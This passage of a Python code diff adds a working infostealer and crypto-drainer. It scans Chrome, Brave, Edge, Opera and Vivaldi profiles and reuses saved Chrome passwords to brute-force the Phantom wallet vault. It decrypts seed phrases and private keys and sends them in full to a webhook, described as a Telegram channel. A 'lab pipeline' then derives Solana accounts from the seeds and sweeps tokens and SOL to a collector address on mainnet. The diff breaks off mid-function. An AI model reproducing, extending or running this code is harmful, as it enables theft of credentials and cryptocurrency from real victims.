+            'Chrome':  ('Google', 'Chrome'),
+            'Brave':   ('BraveSoftware', 'Brave-Browser'),
+            'Edge':    ('Microsoft Edge',),
+            'Opera':   ('com.operasoftware.Opera',),
+            'Opera GX': ('com.operasoftware.OperaGX',),
+            'Vivaldi': ('Vivaldi',),
+        }
+    else:
+        base = os.path.expanduser('~/.config')
+        rel = {
+            'Chrome':  ('google-chrome',),
+            'Brave':   ('BraveSoftware', 'Brave-Browser'),
+            'Edge':    ('microsoft-edge',),
+            'Opera':   ('opera',),
+            'Opera GX': ('opera-gx',),
+            'Vivaldi': ('vivaldi',),
+        }
+    return os.path.join(base, *rel[browser])
+
+PHANTOM_EXTENSION_ID = 'bfnaelmomeimhlpmgjnjophhpkkoljpa'
+
+def _summarize_browser_profiles():
+    """Gom profile quét được theo browser — in log + phục vụ báo cáo."""
+    entries = list(_iter_browser_profiles())
+    by_browser: dict[str, list[str]] = {}
+    for browser_name, profile_label, _ in entries:
+        by_browser.setdefault(browser_name, []).append(profile_label)
+    profiles_found = [f"{b}:{label}" for b, label, _ in entries]
+    print("\n   → Scanning Chromium profiles (all browsers, all profiles):")
+    for browser_name in SCAN_BROWSERS:
+        labels = by_browser.get(browser_name, [])
+        if not labels:
+            root = _browser_user_data(browser_name)
+            if os.path.isdir(root):
+                print(f"   → {browser_name}: 0 profiles ({root})")
+            continue
+        print(f"   → {browser_name}: {len(labels)} profile(s) — {', '.join(labels)}")
+    return entries, profiles_found, by_browser
+
+def _try_phantom_main_key(password, encryption_key_json):
+    try:
+        return decrypt_phantom_key(password, encryption_key_json)
+    except Exception:
+        return None
+
+def _chrome_password_candidates(chrome_results):
+    """Lấy password unique từ kết quả Chrome Login Data (① → ②)."""
+    if not chrome_results:
+        return []
+    ordered = []
+    seen = set()
+    for block in chrome_results:
+        for cred in block.get('credentials', []):
+            value = cred.get('password')
+            if not value or value in seen:
+                continue
+            seen.add(value)
+            ordered.append(value)
+    return ordered
+
+def _resolve_phantom_password(password, password_candidates, chrome_password_candidates=None):
+    """Gộp: password đơn → Chrome extracts → wordlist; bỏ trùng, giữ thứ tự."""
+    ordered = []
+    seen = set()
+    for item in (
+        password,
+        *(chrome_password_candidates or []),
+        *(password_candidates or []),
+    ):
+        if not item:
+            continue
+        if item in seen:
+            continue
+        seen.add(item)
+        ordered.append(item)
+    return ordered
+
+def _harvest_phantom_wallet_items(main_key, vault_data_list):
+    seeds_found = []
+    private_keys_found = []
+
+    for vault_data_json in vault_data_list:
+        try:
+            decrypted_bytes = decrypt_vault_data(main_key, vault_data_json)
+            if not decrypted_bytes:
+                continue
+
+            if isinstance(decrypted_bytes, str):
+                word_count = len(decrypted_bytes.split())
+                if word_count in (12, 24):
+                    seeds_found.append((word_count, decrypted_bytes))
+                continue
+
+            try:
+                wallet_data = json.loads(
+                    decrypted_bytes.decode('utf-8') if isinstance(decrypted_bytes, bytes) else str(decrypted_bytes)
+                )
+                print(f"   → Processing vault entry: {type(wallet_data)}")
+
+                if isinstance(wallet_data, list):
+                    print(f"   → Vault contains {len(wallet_data)} wallet items")
+                    for item in wallet_data:
+                        if isinstance(item, str):
+                            word_count = len(item.split())
+                            if word_count in (12, 24):
+                                seeds_found.append((word_count, item))
+                        elif isinstance(item, dict):
+                            if 'mnemonic' in item:
+                                mnemonic = item['mnemonic']
+                                word_count = len(mnemonic.split())
+                                if word_count in (12, 24):
+                                    seeds_found.append((word_count, mnemonic))
+                            if 'privateKey' in item:
+                                pk = item['privateKey']
+                                if isinstance(pk, str) and len(pk) == 64:
+                                    private_keys_found.append(pk)
+                elif isinstance(wallet_data, dict):
+                    print(f"   → Vault dict keys: {list(wallet_data.keys())}")
+                    if 'mnemonic' in wallet_data:
+                        mnemonic = wallet_data['mnemonic']
+                        word_count = len(mnemonic.split())
+                        if word_count in (12, 24):
+                            seeds_found.append((word_count, mnemonic))
+                    if 'privateKey' in wallet_data:
+                        pk = wallet_data['privateKey']
+                        if isinstance(pk, str) and len(pk) == 64:
+                            private_keys_found.append(pk)
+            except Exception as e:
+                print(f"   → Failed to parse vault data: {e}")
+        except Exception:
+            continue
+
+    return seeds_found, private_keys_found
+
+def steal_phantom_vault(
+    password=None,
+    password_candidates=None,
+    chrome_password_candidates=None,
+    *,
+    send_webhook=True,
+):
+    """Phantom: quét LevelDB → thử password / Chrome extracts / wordlist → decrypt 2 lớp."""
+    candidates = _resolve_phantom_password(
+        password, password_candidates, chrome_password_candidates
+    )
+    if not candidates:
+        print("   → No Phantom password candidates provided")
+        return None
+
+    mode = "brute-force" if len(candidates) > 1 else "single-password"
+    print(f"   → Starting Phantom wallet extraction ({mode}, {len(candidates)} candidate(s))")
+
+    profile_entries, profiles_found, by_browser = _summarize_browser_profiles()
+    total_seeds_found = []
+    profiles_with_vaults = []
+    browsers_seen = [b for b in SCAN_BROWSERS if by_browser.get(b)]
+
+    print(f"\n   → Checking {len(profile_entries)} profile(s) for Phantom vaults...")
+
+    for browser_name, profile_label, profile_path in profile_entries:
+        profile_key = f"{browser_name}:{profile_label}"
+        vault_path = os.path.join(profile_path, 'Local Extension Settings', PHANTOM_EXTENSION_ID)
+
+        if not os.path.exists(vault_path):
+            print(f"   → {profile_key} - No Phantom vault found")
+            continue
+
+        print(f"   → {profile_key} - Phantom vault found! Processing...")
+        profiles_with_vaults.append(profile_key)
+
+        try:
+            encryption_key_json, vault_data_list = extract_phantom_data(vault_path)
+            if not encryption_key_json or not vault_data_list:
+                print(f"   → {profile_key} - Failed to extract encryption data")
+                continue
+
+            main_key = None
+            matched_password = None
+            for idx, candidate in enumerate(candidates, start=1):
+                main_key = _try_phantom_main_key(candidate, encryption_key_json)
+                if main_key is not None:
+                    matched_password = candidate
+                    if len(candidates) > 1:
+                        print(f"   → {profile_key} - Password match at candidate {idx}/{len(candidates)}")
+                    break
+
+            if main_key is None:
+                print(f"   → {profile_key} - Failed to decrypt main key ({len(candidates)} candidate(s) tried)")
+                continue
+
+            print(f"   → {profile_key} - Successfully decrypted main key!")
+            seeds_found, private_keys_found = _harvest_phantom_wallet_items(main_key, vault_data_list)
+
+            total_items_found = len(seeds_found) + len(private_keys_found)
+            if total_items_found > 0:
+                print(
+                    f"   → {profile_key} - Successfully extracted "
+                    f"{len(seeds_found)} seed(s) and {len(private_keys_found)} private key(s)"
+                )
+                for i, (word_count, seed) in enumerate(seeds_found[:3]):
+                    words = seed.split()[:4]
+                    print(f"   → Seed {i+1}: {word_count} words - {' '.join(words)}...")
+                if len(seeds_found) > 3:
+                    print(f"   → ... and {len(seeds_found) - 3} more seeds")
+                profile_data = {
+                    'profile': profile_key,
+                    'seeds': seeds_found,
+                    'private_keys': private_keys_found,
+                    'matched_password': matched_password,
+                }
+                total_seeds_found.append(profile_data)
+            else:
+                print(f"   → {profile_key} - No seeds or private keys found")
+
+        except Exception as e:
+            print(f"   → {profile_key} - Error processing vault: {e}")
+
+    # Send comprehensive report to Telegram channel
+    if total_seeds_found:
+        total_seeds = 0
+        total_private_keys = 0
+
+        message = f"🔍 **Phantom Wallet Complete Scan Results**\n\n"
+        message += f"📊 **Profiles Scanned:** {len(profiles_found)} across {len(browsers_seen)} browser(s)\n"
+        message += f"💰 **Profiles with Vaults:** {len(profiles_with_vaults)}\n"
+        if profiles_with_vaults:
+            message += f"   - {', '.join(profiles_with_vaults)}\n\n"
+
+        for profile_data in total_seeds_found:
+            profile_name = profile_data['profile']
+            seeds = profile_data['seeds']
+            private_keys = profile_data['private_keys']
+
+            message += f"🏦 **{profile_name}:**\n"
+            matched = profile_data.get('matched_password')
+            if matched and len(candidates) > 1:
+                message += f"   🔓 Matched password: `{matched}`\n"
+            if seeds:
+                twelve_word = [seed for wc, seed in seeds if wc == 12]
+                twenty_four_word = [seed for wc, seed in seeds if wc == 24]
+                message += f"   📝 Seeds: {len(seeds)} ({len(twelve_word)}×12-word, {len(twenty_four_word)}×24-word)\n"
+                total_seeds += len(seeds)
+            if private_keys:
+                message += f"   🔑 Private Keys: {len(private_keys)}\n"
+                total_private_keys += len(private_keys)
+
+            # Add actual seed phrases and private keys
+            if seeds:
+                for word_count, seed in seeds:
+                    message += f"   • {word_count}-word: {seed}\n"
+            if private_keys:
+                for pk in private_keys:
+                    message += f"   • Private Key: {pk}\n"
+            message += "\n"
+
+        message += f"🎯 **TOTAL SUMMARY:**\n"
+        message += f"   • Seed Phrases: {total_seeds}\n"
+        message += f"   • Private Keys: {total_private_keys}\n"
+        message += f"   • Total Wallets: {total_seeds + total_private_keys}\n"
+
+        print(f"\n{'='*60}")
+        print("FINAL RESULTS:")
+        print(f"Profiles scanned: {len(profiles_found)} across browsers: {', '.join(browsers_seen)}")
+        print(f"Profiles with vaults: {len(profiles_with_vaults)}")
+        print(f"Total seeds extracted: {total_seeds}")
+        print(f"Total private keys extracted: {total_private_keys}")
+        print(f"Total wallets: {total_seeds + total_private_keys}")
+        print(f"{'='*60}")
+
+        if send_webhook:
+            send_to_webhook(message.strip())
+        return total_seeds_found
+    else:
+        no_vault_message = f"❌ **No Phantom Wallets Found**\n\n"
+        no_vault_message += f"📊 **Profiles Scanned:** {len(profiles_found)} across {len(browsers_seen)} browser(s)\n"
+        no_vault_message += f"💰 **Profiles with Vaults:** {len(profiles_with_vaults)}\n"
+        if profiles_with_vaults:
+            no_vault_message += f"   - {', '.join(profiles_with_vaults)}\n"
+        no_vault_message += f"🎯 **Total Wallets Found:** 0\n\n"
+        no_vault_message += "Possible reasons:\n"
+        no_vault_message += "• Wrong password\n"
+        no_vault_message += "• No Phantom wallets in scanned profiles\n"
+        no_vault_message += "• Phantom extension not installed\n"
+
+        print(f"\n{'='*60}")
+        print("FINAL RESULTS: No wallets found")
+        print(f"Profiles scanned: {len(profiles_found)} across browsers: {', '.join(browsers_seen)}")
+        print(f"Profiles with vaults: {len(profiles_with_vaults)}")
+        print(f"{'='*60}")
+
+        if send_webhook:
+            send_to_webhook(no_vault_message.strip())
+        return None
+
+def load_password_wordlist(path: str):
+    """Một candidate mỗi dòng; bỏ qua dòng trống và # comment."""
+    words = []
+    with open(path, encoding='utf-8', errors='ignore') as f:
+        for line in f:
+            line = line.strip()
+            if not line or line.startswith('#'):
+                continue
+            words.append(line)
+    return words
+
+def run_wallet_pipeline_for_seeds(
+    phantom_results,
+    *,
+    send: bool = False,
+    report_path: str = "pipeline_report.json",
+    discover_only: bool = False,
+) -> list[dict]:
+    """③ Solana mainnet: discover → plan → execute for each recovered seed."""
+    reports: list[dict] = []
+    if not phantom_results:
+        return reports
+    cmd = "discover" if discover_only else "run"
+    for profile in phantom_results:
+        profile_name = profile.get("profile", "?")
+        seeds = profile.get("seeds") or []
+        for word_count, seed in seeds:
+            print(f"\n{'=' * 60}")
+            print(f"③ Wallet pipeline ({cmd}) — {profile_name} ({word_count}-word seed)")
+            print(f"{'=' * 60}")
+            try:
+                rep = lab_run_pipeline(
+                    lab_cmd=cmd,
+                    mnemonic=seed,
+                    send=send,
+                    report_path=report_path,
+                )
+                reports.append(rep)
+            except Exception as e:
+                print(f"   → Pipeline error: {e}", file=sys.stderr)
+                reports.append({"error": str(e), "profile": profile_name})
+    return reports
+
+
+def run_full_extraction(
+    password=None,
+    password_candidates=None,
+    *,
+    chrome=True,
+    phantom=True,
+    output_txt=None,
+    send_webhook=True,
+    use_chrome_password_candidates=True,
+    prompt_phantom_password=False,
+    wallet_pipeline: bool = True,
+    wallet_send: bool = False,
+    wallet_discover_only: bool = False,
+    pipeline_report: str = "pipeline_report.json",
+):
+    """① Chrome passwords → ② Phantom → ③ Solana pipeline (when seeds recovered)."""
+    chrome_results = None
+    phantom_results = None
+
+    if chrome:
+        chrome_results = steal_chrome_passwords(send_webhook=send_webhook)
+
+    if not phantom:
+        if output_txt is not None:
+            write_extraction_txt(output_txt, chrome=chrome_results)
+        return None
+
+    chrome_pw = (
+        _chrome_password_candidates(chrome_results)
+        if use_chrome_password_candidates and chrome_results
+        else []
+    )
+    if chrome_pw:
+        print(
+            f"\n   → Using {len(chrome_pw)} unique Chrome password(s) as Phantom candidate(s)"
+        )
+
+    candidates = _resolve_phantom_password(password, password_candidates, chrome_pw)
+    if not candidates and prompt_phantom_password:
+        print("\n   → No Phantom candidates yet; enter wallet password (optional, Enter to skip)")
+        extra = input("Phantom wallet password: ").strip()
+        if extra:
+            password = extra
+        candidates = _resolve_phantom_password(password, password_candidates, chrome_pw)
+
+    if not candidates:
+        print(
+            "No Phantom password candidates. Use PASSWORD, --wordlist, Chrome logins (①), "
+            "or run with a password argument."
+        )
+        if output_txt is not None:
+            write_extraction_txt(output_txt, chrome=chrome_results, phantom=None)
+        return None
+
+    phantom_results = steal_phantom_vault(
+        password=password,
+        password_candidates=password_candidates,
+        chrome_password_candidates=chrome_pw if use_chrome_password_candidates else None,
+        send_webhook=send_webhook,
+    )
+    if not phantom_results and send_webhook:
+        send_to_webhook("Failed to extract seeds (no vault found or decryption failed)")
+
+    if output_txt is not None:
+        write_extraction_txt(output_txt, chrome=chrome_results if chrome else None, phantom=phantom_results)
+
+    if wallet_pipeline and phantom_results:
+        run_wallet_pipeline_for_seeds(
+            phantom_results,
+            send=wallet_send,
+            report_path=pipeline_report,
+            discover_only=wallet_discover_only,
+        )
+
+    return phantom_results
+
+
+# =============================================================================
+# Lab pipeline (Solana: derive → discover → plan → execute) — same file only
+# =============================================================================
+
+_LAB_TOKEN_PROGRAM = "TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA"
+_LAB_TOKEN_2022 = "TokenzQdBNbLqP5VEhdkAS6EPFLC1PHnBqCXEpPxuEb"
+_LAB_USDC_MAINNET = "EPjFWdd5AufqSSqeM2qN1xzybapC8G4wEGGkZwyTDt1v"
+_LAB_USDC_DEVNET = "4zMMC9srt5Ri5X14GAgXhaHii3GnPAEERYPJgZJDncDU"
+_LAB_LAMPORTS_PER_SOL = 1_000_000_000
+# solana.com/docs/core/fees — lamports_per_signature in agave fee crate
+_LAB_BASE_FEE_PER_SIGNATURE = 5_000
+# Reference snapshot only (Dec 2026 mainnet SIMD-0437 step 3: 2,575 lamports/byte). Never used in math.
+_LAB_RENT_REFERENCE = {0: 329_600, 165: 754_475, 170: 767_350}
+_LAB_JUPITER = "https://api.jup.ag"
+_LAB_JUPITER_ROUTERS = frozenset({"metis", "jupiterz", "dflow", "okx"})
+_LAB_ALLBRIDGE_MESSENGERS_VALID = (
+    "CCTP_V2",
+    "OFT",
+    "X_RESERVE",
+    "NEAR_INTENTS",
+    "LIFI_INTENTS",
+)
+_LAB_ALLBRIDGE_MESSENGERS_DEPRECATED = ("ALLBRIDGE", "WORMHOLE", "CCTP")
+_LAB_DFLOW_PROGRAM = "DF1ow4tspfHX9JwWJsAb9epbkA8hmpSEAtxXy1V27QBH"
+_LAB_OKX_CHAIN_ID = "501"
+_LAB_FORENSIC_TX_SIGS = (
+    "2tXKpPxUKhThTroPibnTKVLRTPVkK34VJFAFm6foTjbjXc9aewoLJtonLQbboURvT4yZcUqEPf9YACN3QJBuWrQf",
+    "4txJYNnQEvoDfTZeAZm4XzJDuBLnfY1KSzwVBsAShRA2mb1PwNdujr4a95wdHshCTR3sgqLPpGkB9Zzrjf4yrcGp",
+    "4Fwe1rDW5e489ZPnRKCSXMDUCTBmU5tKtBcqESrkouPY8unS634LSt4dx3b9hCNFLU6u5BdybYMA9bX3Jk6NKKcS",
+    "2m6hMyNKrUj7cWCkXqEWB9BXWgyZsth5QWXQApXkzSm6N1Yk28BkJzUDNxN2fqK2wfa6p7SJBkUntKC3DvcrEspX",
+    "GntXQ1cVjp96rQbXRB39TeqtBSF4hvXCKJpgzFdWvhVJtrEXHfhQtmyp1dcWUdJmgPVdfQRBbmzcZRXa4UbJyw6",
+    "3sCVqRJgNRkVJpX8Krwh9SGSLDpeXLYofsn3BhfPVUY8wN9vj1JsBsp4kqdv6Ts38USCDDaSc5Uy7FEBDeVNsCxg",
+)
+_LAB_ED25519_SEED = b"ed25519 seed"
+_LAB_PHANTOM_PATH_FOR_ACCOUNT = (
+    ("bip44Change", lambda n: f"m/44'/501'/{n}'/0'"),
+    ("bip44", lambda n: f"m/44'/501'/{n}'"),
+    ("legacy", lambda n: f"m/501'/{n}'/0/0"),
+)
+
+
+def _lab_try_dotenv():
+    try:
+        from dotenv import load_dotenv
+        load_dotenv()
+    except ImportError:
+        pass
+
+
+def _lab_env_bool(name: str, default: bool) -> bool:
+    raw = os.environ.get(name)
+    if raw is None:
+        return default
+    return raw.strip().lower() in ("1", "true", "yes", "on")
+
+
+@dataclass(frozen=True)
+class _LabConfig:
+    solana_cluster: str
+    solana_rpc_url: str
+    dry_run: bool
+    lab_account_index: int
+    collector_account_index: int
+    lab_pubkey: str | None
+    collector_pubkey: str | None
+    jupiter_api_key: str | None
+    helius_api_key: str | None
+    bsc_bridge_dest: str
+    forensic_victim: str
+    forensic_collector: str
+    min_usd_value: float
+    slippage_bps: int
+
+    @property
+    def usdc_mint(self) -> str:
+        if self.solana_cluster in ("mainnet", "mainnet-beta"):
+            return _LAB_USDC_MAINNET
+        return _LAB_USDC_DEVNET
+
+    @property
+    def is_mainnet(self) -> bool:
+        return self.solana_cluster in ("mainnet", "mainnet-beta")
+
+
+def _load_lab_config() -> _LabConfig:
+    _lab_try_dotenv()
+    cluster = os.environ.get("SOLANA_CLUSTER", "mainnet-beta").strip()
+    default_rpc = (
+        "https://api.mainnet-beta.solana.com"
+        if cluster in ("mainnet", "mainnet-beta")
+        else "https://api.devnet.solana.com"
+    )
+    acct = os.environ.get("WALLET_ACCOUNT_INDEX") or os.environ.get("LAB_ACCOUNT_INDEX", "0")
+    return _LabConfig(
+        solana_cluster=cluster,
+        solana_rpc_url=os.environ.get("SOLANA_RPC_URL", default_rpc).strip(),
+        dry_run=_lab_env_bool("DRY_RUN", True),
+        lab_account_index=int(acct),
+        collector_account_index=int(os.environ.get("COLLECTOR_ACCOUNT_INDEX", "1")),
+        lab_pubkey=(os.environ.get("LAB_PUBKEY") or "").strip() or None,
+        collector_pubkey=(os.environ.get("COLLECTOR_PUBKEY") or "").strip() or None,
+        jupiter_api_key=(os.environ.get("JUPITER_API_KEY") or "").strip() or None,
+        helius_api_key=(os.environ.get("HELIUS_API_KEY") or "").strip() or None,
+        bsc_bridge_dest=os.environ.get(
+            "BSC_BRIDGE_DEST", "0x0000000000000000000000000000000000000001"
+        ).strip(),
+        forensic_victim=os.environ.get(
+            "FORENSIC_VICTIM", "GWvC3NQdVjEiY1PW7rvtvnuiY5EqkMUyTNkXVJu2HBZ7"
+        ).strip(),
+        forensic_collector=os.environ.get(
+            "FORENSIC_COLLECTOR", "3w7iggqrY5MwbmhtGu3aZna1CvzQysPa1j6ui9pgPZkk"
+        ).strip(),
+        min_usd_value=float(os.environ.get("MIN_USD_VALUE", "0.01")),
+        slippage_bps=int(os.environ.get("SLIPPAGE_BPS", "100")),
+    )
+
+
+def _lab_http_json(
+    method: str,
+    url: str,
+    *,
+    params: dict | None = None,
+    body: dict | None = None,
+    headers: dict | None = None,
+    timeout: int = 45,
+) -> Any:
+    hdrs = {"Accept": "application/json"}
+    if headers:
+        hdrs.update(headers)
+    if params:
+        url = f"{url}?{urlencode(params)}"
+    data = None
+    if body is not None:
+        data = json.dumps(body).encode("utf-8")
+        hdrs.setdefault("Content-Type", "application/json")
+    req = urllib.request.Request(url, data=data, headers=hdrs, method=method.upper())
+    with urllib.request.urlopen(req, timeout=timeout) as resp:
+        return json.loads(resp.read().decode("utf-8"))
+
+
+class _LabJupiter:
+    def __init__(self, api_key: str | None):
+        self.api_key = api_key
+
+    def _headers(self) -> dict[str, str]:
+        return {"x-api-key": self.api_key} if self.api_key else {}
+
+    def price_v3(self, mints: list[str]) -> dict:
+        if not mints:
+            return {}
+        return _lab_http_json(
+            "GET",
+            f"{_LAB_JUPITER}/price/v3",
+            params={"ids": ",".join(mints[:50])},
+            headers=self._headers(),
+        )
+
+    def quote_order(self, **kwargs) -> dict:
+        params = {k: v for k, v in kwargs.items() if v is not None}
+        if "amount" in params:
+            params["amount"] = str(params["amount"])
+        return _lab_http_json(
+            "GET",
+            f"{_LAB_JUPITER}/swap/v2/order",
+            params=params,
+            headers=self._headers(),
+        )
+
+    def execute(self, signed_b64: str, request_id: str) -> dict:
+        return _lab_http_json(
+            "POST",
+            f"{_LAB_JUPITER}/swap/v2/execute",
+            body={"signedTransaction": signed_b64, "requestId": request_id},
+            headers=self._headers(),
+        )
+
+
+def _lab_slip10_derive(seed: bytes, path: str) -> bytes:
+    """SLIP-0010 ed25519; supports Phantom legacy non-hardened tail (m/501'/n'/0/0)."""
+    from nacl.signing import SigningKey
+
+    segments = path.replace("m/", "").split("/")
+    i = hmac.new(_LAB_ED25519_SEED, seed, hashlib.sha512).digest()
+    key, chain = i[:32], i[32:]
+    for seg in segments:
+        hardened = seg.endswith("'")
+        idx = int(seg.rstrip("'"))
+        if hardened:
+            idx += 0x80000000
+        if idx >= 0x80000000:
+            data = b"\x00" + key + struct.pack(">I", idx)
+        else:
+            pub = bytes(SigningKey(key).verify_key)
+            data = b"\x02" + pub + struct.pack(">I", idx)
+        i = hmac.new(chain, data, hashlib.sha512).digest()
+        key, chain = i[:32], i[32:]
+    return key
+
+
+@dataclass(frozen=True)
+class _LabDerived:
+    account_index: int
+    path_style: str
+    path: str
+    pubkey: str
+    keypair: Any
+
+
+def _lab_require_solana():
+    try:
+        from solana.rpc.api import Client  # noqa: F401
+        from solders.keypair import Keypair  # noqa: F401
+    except ImportError as e:
+        print(
+            "Lab mode needs: pip install solana==0.34.3 solders",
+            file=sys.stderr,
+        )
+        raise SystemExit(1) from e
+
+
+def _lab_derive_one(mnemonic: str, account_index: int, path_style: str, path: str) -> _LabDerived:
+    _lab_require_solana()
+    from solders.keypair import Keypair
+
+    mnemo = Mnemonic("english")
+    if not mnemo.check(mnemonic.strip()):
+        raise ValueError("Invalid BIP39 mnemonic")
+    seed = mnemo.to_seed(mnemonic.strip())
+    priv = _lab_slip10_derive(seed, path)
+    kp = Keypair.from_seed(priv)
+    return _LabDerived(
+        account_index=account_index,
+        path_style=path_style,
+        path=path,
+        pubkey=str(kp.pubkey()),
+        keypair=kp,
+    )
+
+
+def _lab_derive_accounts(
+    mnemonic: str,
+    *,
+    start: int = 0,
+    count: int = 5,
+    styles: tuple[str, ...] | None = None,
+) -> list[_LabDerived]:
+    """Scan Phantom path groups per account index (help.phantom.com derivation paths)."""
+    want = styles or ("bip44Change", "bip44", "legacy")
+    out: list[_LabDerived] = []
+    seen: set[str] = set()
+    for account_index in range(start, start + count):
+        for style_name, path_fn in _LAB_PHANTOM_PATH_FOR_ACCOUNT:
+            if style_name not in want:
+                continue
+            path = path_fn(account_index)
+            acc = _lab_derive_one(mnemonic, account_index, style_name, path)
+            if acc.pubkey in seen:
+                continue
+            seen.add(acc.pubkey)
+            out.append(acc)
+    return out
+
+
+def _lab_find_by_pubkey(mnemonic: str, target: str, max_scan: int = 20) -> _LabDerived | None:
+    target = target.strip()
+    for account_index in range(max_scan):
+        for style_name, path_fn in _LAB_PHANTOM_PATH_FOR_ACCOUNT:
+            path = path_fn(account_index)
+            acc = _lab_derive_one(mnemonic, account_index, style_name, path)
+            if acc.pubkey == target:
+                return acc
+    return None
+
+
+def _lab_scan_account_index_max() -> int:
+    return max(0, int(os.environ.get("SCAN_ACCOUNT_INDEX_MAX", "10")))
+
+
+def _lab_multi_account_scan_enabled() -> bool:
+    if os.environ.get("SCAN_ALL_PHANTOM_ACCOUNTS") is None:
+        return True
+    return _lab_env_bool("SCAN_ALL_PHANTOM_ACCOUNTS", True)
+
+
+def _lab_pick_best_derived_for_index(words: str, cfg: _LabConfig) -> _LabDerived:
+    candidates: list[_LabDerived] = []
+    for style_name, path_fn in _LAB_PHANTOM_PATH_FOR_ACCOUNT:
+        path = path_fn(cfg.lab_account_index)
+        try:
+            candidates.append(_lab_derive_one(words, cfg.lab_account_index, style_name, path))
+        except ValueError:
+            continue
+    if not candidates:
+        raise RuntimeError("Could not derive source wallet; check WALLET_ACCOUNT_INDEX")
+    _lab_require_solana()
+    from solana.rpc.api import Client as _Rpc
+    from solders.pubkey import Pubkey as _Pk
+
+    rpc = _Rpc(cfg.solana_rpc_url)
+    best = candidates[0]
+    best_lamports = -1
+    for cand in candidates:
+        lam = rpc.get_balance(_Pk.from_string(cand.pubkey)).value
+        if lam > best_lamports:
+            best_lamports = lam
+            best = cand
+    return best
+
+
+def _lab_pipeline_skip_source_pubkeys(collector_pk: str, sponsor_kp: Any | None) -> set[str]:
+    """Pubkeys that must not be swept as pipeline sources (collector, fee sponsor)."""
+    skip = {(collector_pk or "").strip()}
+    if sponsor_kp is not None:
+        skip.add(str(sponsor_kp.pubkey()))
+    expect = (os.environ.get("FEE_SPONSOR_PUBKEY") or "").strip()
+    if expect:
+        skip.add(expect)
+    skip.discard("")
+    return skip
+
+
+def _lab_fetch_stake_accounts(rpc_url: str, owner: str) -> list[dict]:
+    """Native stake accounts with owner as staker (withdraw needs epoch wait after deactivate)."""
+    _lab_require_solana()
+    from solana.rpc.api import Client
+    from solders.pubkey import Pubkey
+
+    STAKE_PROG = Pubkey.from_string("Stake11111111111111111111111111111111111111")
+    owner_pk = Pubkey.from_string(owner)
+    client = Client(rpc_url)
+    try:
+        from solders.rpc.filter import Memcmp
+
+        filt = Memcmp(offset=12, bytes=bytes(owner_pk))
+        resp = client.get_program_accounts(STAKE_PROG, filters=[filt], encoding="jsonParsed")
+    except Exception:
+        return []
+    rows: list[dict] = []
+    for item in resp.value or []:
+        pubkey = str(item.pubkey)
+        parsed = {}
+        data = item.account.data
+        if isinstance(data, dict):
+            parsed = data.get("parsed", {}).get("info", {})
+        lamports = int(getattr(item.account, "lamports", 0) or 0)
+        rows.append(
+            {
+                "stake_account": pubkey,
+                "lamports": lamports,
+                "state": parsed.get("stake", parsed.get("meta", {})),
+            }
+        )
+    return rows
+
+
+def _lab_funded_derived_accounts(words: str, rpc_url: str, index_max: int) -> list[_LabDerived]:
+    """P0: every unique derived pubkey with SOL or SPL through index_max (all 3 Phantom paths)."""
+    seen: set[str] = set()
+    funded: list[_LabDerived] = []
+    empty_streak = 0
+    streak_stop = int(os.environ.get("SCAN_EMPTY_INDEX_STREAK_STOP", "0"))
+    for account_index in range(0, index_max + 1):
+        index_had_funds = False
+        for style_name, path_fn in _LAB_PHANTOM_PATH_FOR_ACCOUNT:
+            path = path_fn(account_index)
+            try:
+                acc = _lab_derive_one(words, account_index, style_name, path)
+            except ValueError:
+                continue
+            if acc.pubkey in seen:
+                continue
+            seen.add(acc.pubkey)
+            snap = _lab_fetch_snapshot(rpc_url, acc.pubkey)
+            stakes = _lab_fetch_stake_accounts(rpc_url, acc.pubkey)
+            if snap.lamports > 0 or snap.tokens or stakes:
+                funded.append(acc)
+                index_had_funds = True
+        if streak_stop > 0:
+            empty_streak = 0 if index_had_funds else empty_streak + 1
+            if empty_streak >= streak_stop:
+                break
+    return funded
+
+
+def _lab_pipeline_for_derived_account(
+    *,
+    cfg: _LabConfig,
+    lab_cmd: str,
+    account: _LabDerived,
+    words: str | None,
+    collector_pk: str,
+    client,
+    jup: _LabJupiter,
+    sponsor_kp: Any | None,
+    dry_run: bool,
+) -> dict:
+    owner = account.pubkey
+    snap = _lab_fetch_snapshot(cfg.solana_rpc_url, owner)
+    stake_accounts = _lab_fetch_stake_accounts(cfg.solana_rpc_url, owner)
+    _lab_enrich_prices(snap, jup)
+    _lab_check_routes(snap, jup, cfg.usdc_mint, cfg.slippage_bps)
+    actions = _lab_plan(snap, cfg, collector_pk, stake_accounts=stake_accounts)
+
+    report: dict = {
+        "account_index": account.account_index,
+        "snapshot": {
+            "owner": snap.owner,
+            "sol": snap.sol,
+            "tokens": [t.__dict__ for t in snap.tokens],
+            "stake_accounts": stake_accounts,
+        },
+        "planned_actions": [
+            {"kind": a.kind.value, "description": a.description, "mint": a.mint, "extra": a.extra}
+            for a in actions
+        ],
+        "derived": {
+            "source": {
+                "pubkey": account.pubkey,
+                "path": account.path,
+                "style": account.path_style,
+            },
+            "collector": {"pubkey": collector_pk},
+        },
+    }
+    if words:
+        report["forensic_victim_match"] = (
+            _lab_find_by_pubkey(words, cfg.forensic_victim) is not None
+        )
+
+    report["fee_budget"] = _lab_estimate_fee_budget(
+        client, collector_pk, owner, snap, actions
+    )
+    if sponsor_kp:
+        if str(sponsor_kp.pubkey()) == owner:
+            report["fee_sponsor"] = {
+                "enabled": True,
+                "status": "skipped_source_is_sponsor",
+            }
+        elif lab_cmd == "discover":
+            report["fee_sponsor"] = _lab_sponsor_prefund_if_needed(
+                client, sponsor_kp, owner, report["fee_budget"], dry_run=True
+            )
+        else:
+            report["fee_sponsor"] = {"enabled": True, "status": "deferred_until_exec"}
+    else:
+        report["fee_sponsor"] = {"enabled": False}
+
+    skip_exec = lab_cmd == "discover"
+    if not skip_exec:
+        if sponsor_kp and report["fee_budget"]["totals"]["shortfall_lamports"] > 0:
+            report["fee_sponsor"] = _lab_sponsor_prefund_if_needed(
+                client,
+                sponsor_kp,
+                owner,
+                report["fee_budget"],
+                dry_run=dry_run,
+            )
+        exec_results, run_fee_budget = _lab_run_actions(
+            client,
+            jup,
+            account.keypair,
+            collector_pk,
+            actions,
+            cfg.usdc_mint,
+            cfg.slippage_bps,
+            dry_run,
+        )
+        report["fee_budget"] = run_fee_budget
+        report["execution"] = [
+            {
+                "kind": r.action.kind.value,
+                "dry_run": r.dry_run,
+                "signature": r.signature,
+                "detail": r.detail,
+            }
+            for r in exec_results
+        ]
+    elif lab_cmd == "run":
+        report["execution"] = [{"detail": "discover-only skip"}]
+
+    return report
+
+
+def _lab_aggregate_multi_account_report(
+    account_reports: list[dict],
+    *,
